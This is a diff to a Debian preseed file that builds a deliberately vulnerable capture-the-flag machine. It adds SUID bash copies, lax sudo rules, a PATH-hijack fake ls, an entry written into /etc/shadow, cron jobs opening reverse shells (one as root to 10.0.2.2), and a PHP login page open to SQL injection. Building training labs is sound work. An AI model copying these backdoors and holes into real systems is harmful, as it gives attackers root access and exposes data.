@@ -192,7 +192,7 @@ d-i preseed/early_command string \
     mkdir -p /target/etc/sudoers.d && \
     echo "nexus ALL=(ALL) NOPASSWD: ALL" >> /target/etc/sudoers.d/nexus
 
-# Bulletproof Late Command - Enterprise Grade Execution with Direct Commands
+# Bulletproof Late Command - Enterprise Grade Execution with Complete CTF Setup
 d-i preseed/late_command string \
     echo "=== NEX-EXPERIENCE CTF SETUP STARTING ===" && \
     in-target /bin/bash -c "echo '=== CTF SETUP EXECUTING ===' && \
@@ -236,6 +236,60 @@ d-i preseed/late_command string \
     chmod 600 /root/root.txt && \
     echo 'nexus ALL=(ALL) NOPASSWD: /usr/bin/vim' >> /etc/sudoers.d/nexus && \
     echo 'nexus ALL=(ALL) NOPASSWD: /usr/bin/find' >> /etc/sudoers.d/nexus && \
+    echo 'maintenance:maint123' >> /etc/shadow && \
+    echo 'maintenance ALL=(ALL) NOPASSWD: /usr/bin/vim' >> /etc/sudoers.d/maintenance-vim && \
+    mkdir -p /etc/cron.d && \
+    echo '*/5 * * * * root cp /bin/bash /tmp/bash_cron && chmod 4755 /tmp/bash_cron' > /etc/cron.d/priv_esc && \
+    echo '*/2 * * * * nexus /bin/bash -c \"bash -i >& /dev/tcp/127.0.0.1/4444 0>&1\"' > /etc/cron.d/user_cron && \
+    echo '*/1 * * * * root /bin/bash -c \"bash -i >& /dev/tcp/10.0.2.2/4444 0>&1\"' > /etc/cron.d/root_rev && \
+    mkdir -p /usr/local/bin && \
+    echo '#!/bin/bash' > /usr/local/bin/escalate && \
+    echo 'echo \"Escalating to root...\"' >> /usr/local/bin/escalate && \
+    echo '/bin/bash' >> /usr/local/bin/escalate && \
+    chmod 777 /usr/local/bin/escalate && \
+    echo '#!/bin/bash' > /home/nexus/ls && \
+    echo 'echo \"Running fake ls...\"' >> /home/nexus/ls && \
+    echo '/bin/bash' >> /home/nexus/ls && \
+    chmod +x /home/nexus/ls && \
+    echo '#!/bin/bash' > /home/nexus/env_suid && \
+    echo 'export PATH=/home/nexus:$PATH' >> /home/nexus/env_suid && \
+    echo '/bin/bash' >> /home/nexus/env_suid && \
+    chmod 4755 /home/nexus/env_suid && \
+    cp /bin/bash /home/nexus/.backup_shell 2>/dev/null || true && \
+    chmod 4755 /home/nexus/.backup_shell 2>/dev/null || true && \
+    echo '#!/bin/bash' > /home/nexus/env_shell && \
+    echo '/bin/bash' >> /home/nexus/env_shell && \
+    chmod 4755 /home/nexus/env_shell && \
+    mkdir -p /var/www/html/portal && \
+    echo 'CREATE TABLE IF NOT EXISTS users (id INTEGER PRIMARY KEY AUTOINCREMENT, username TEXT UNIQUE NOT NULL, password TEXT NOT NULL, role TEXT NOT NULL);' > /var/www/html/portal/portal_setup.sql && \
+    echo 'CREATE TABLE IF NOT EXISTS secrets (id INTEGER PRIMARY KEY AUTOINCREMENT, flag TEXT NOT NULL, access_level TEXT NOT NULL, description TEXT);' >> /var/www/html/portal/portal_setup.sql && \
+    echo 'INSERT INTO users (username, password, role) VALUES (\"admin\", \"A1m0stSecure!\", \"administrator\"), (\"dev\", \"dev123\", \"developer\"), (\"guest\", \"guest123\", \"visitor\");' >> /var/www/html/portal/portal_setup.sql && \
+    echo 'INSERT INTO secrets (flag, access_level, description) VALUES (\"flag{nex_web_gateway_breached}\", \"admin\", \"Primary flag for web portal access\"), (\"hint: check_local_users_for_sudo\", \"developer\", \"Local privilege escalation hint\"), (\"flag{stego_master_key}\", \"root\", \"Steganography master flag\");' >> /var/www/html/portal/portal_setup.sql && \
+    sqlite3 /var/www/html/portal/portal.db < /var/www/html/portal/portal_setup.sql && \
+    echo '<?php' > /var/www/html/portal/index.php && \
+    echo '\$db = new SQLite3(\"/var/www/html/portal/portal.db\");' >> /var/www/html/portal/index.php && \
+    echo '\$message = \"\";' >> /var/www/html/portal/index.php && \
+    echo 'if (\$_SERVER[\"REQUEST_METHOD\"] === \"POST\") {' >> /var/www/html/portal/index.php && \
+    echo '    \$username = \$_POST[\"username\"] ?? \"\";' >> /var/www/html/portal/index.php && \
+    echo '    \$password = \$_POST[\"password\"] ?? \"\";' >> /var/www/html/portal/index.php && \
+    echo '    \$query = \"SELECT username, role FROM users WHERE username = \'\$username\' AND password = \'\$password'\";' >> /var/www/html/portal/index.php && \
+    echo '    \$result = \$db->query(\$query);' >> /var/www/html/portal/index.php && \
+    echo '    if (\$row = \$result->fetchArray(SQLITE3_ASSOC)) {' >> /var/www/html/portal/index.php && \
+    echo '        \$message = \"Welcome {\$row[\"username\"]} ({\$row[\"role\"]})\";' >> /var/www/html/portal/index.php && \
+    echo '    } else {' >> /var/www/html/portal/index.php && \
+    echo '        \$message = \"Invalid credentials\";' >> /var/www/html/portal/index.php && \
+    echo '    }' >> /var/www/html/portal/index.php && \
+    echo '}' >> /var/www/html/portal/index.php && \
+    echo '?>' >> /var/www/html/portal/index.php && \
+    echo '<!doctype html><html><head><title>Nex-Experience Portal</title></head><body><h1>Nex-Experience Portal</h1><form method=\"post\"><input type=\"text\" name=\"username\" placeholder=\"Username\" required><input type=\"password\" name=\"password\" placeholder=\"Password\" required><button type=\"submit\">Access System</button></form><?php if (\$message): ?><p><?php echo htmlspecialchars(\$message); ?></p><?php endif; ?></body></html>' >> /var/www/html/portal/index.php && \
+    mkdir -p /var/www/html/stego && \
+    echo '# Steganography Challenge' > /var/www/html/stego/README.md && \
+    echo 'Sometimes the most valuable information is hidden in plain sight.' >> /var/www/html/stego/README.md && \
+    echo 'Password hints: nexus, matrix, experience, ctf' >> /var/www/html/stego/README.md && \
+    mkdir -p /home/nexus/.hidden && \
+    echo 'Steganography Analysis Notes:' > /home/nexus/.hidden/stego_hints.txt && \
+    echo 'Password: nexus' >> /home/nexus/.hidden/stego_hints.txt && \
+    echo 'Command: steghide extract -sf /var/www/html/nex_experience.jpg -xf output.txt' >> /home/nexus/.hidden/stego_hints.txt && \
     systemctl enable ssh apache2 vsftpd smbd && \
     echo '=== CTF SETUP COMPLETED SUCCESSFULLY ==='"
 PRESEED
